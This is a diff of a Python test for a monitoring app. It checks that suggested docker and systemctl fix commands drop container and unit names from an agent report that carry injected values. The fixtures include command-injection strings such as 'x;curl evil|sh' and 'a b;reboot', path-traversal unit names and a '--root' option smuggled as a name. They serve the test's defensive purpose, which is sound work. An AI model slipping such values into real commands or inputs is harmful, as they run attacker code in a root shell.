@@ -269,13 +269,17 @@ async def test_api_gives_advice(client, auth_headers):
 
 def test_fix_commands_quote_names_from_report(monkeypatch):
     """Имена контейнеров и юнитов - из отчета агента, а команду человек копирует в root-шелл:
-    "x;curl ..|sh" в имени не должно стать его командой. Обычные имена - как раньше, без кавычек."""
+    "x;curl ..|sh" в имени, путь вместо юнита (enable подключил бы чужой файл) и ключ systemctl в
+    команду не идут, про них шаг словами. Обычные имена - как раньше, без кавычек."""
     from app import reboot_survive
-    monkeypatch.setattr(reboot_survive, "units", lambda rep, now: [{"unit": "ok@1.service"}, {"unit": "a b;reboot"}])
+    monkeypatch.setattr(reboot_survive, "units", lambda rep, now: [{"unit": u} for u in (
+        "ok@1.service", "a b;reboot", "/tmp/evil.service", "../evil.service", "--root=/tmp", "-x.service", "a*.service",
+        "ok.service\n", "noext")])
     rep = {"os": "Ubuntu 24.04.1 LTS", "os_upd": _upd(reboot=True, reboot_ts=T - 10 * DAY, reboot_pkgs=["linux-image"]),
            "docker": {"access": True, "containers": [
                {"name": "cadvisor", "image": "x", "state": "running", "policy": "no", "status": "Up 2 years"},
                {"name": "x;curl evil|sh", "image": "y", "state": "running", "policy": "no", "status": "Up 2 days"}]}}
     steps = {s["id"]: s.get("cmd") for s in {a["kind"]: a["fix"] for a in os_support.advice(rep, NOW)}["reboot"]}
-    assert steps["noboot_docker"] == "sudo docker update --restart unless-stopped cadvisor 'x;curl evil|sh'"
-    assert steps["noboot_units"] == "sudo systemctl enable ok@1.service 'a b;reboot'"
+    assert steps["noboot_docker"] == "sudo docker update --restart unless-stopped cadvisor"
+    assert steps["noboot_units"] == "sudo systemctl enable ok@1.service"
+    assert "noboot_bad" in steps and steps["noboot_bad"] is None
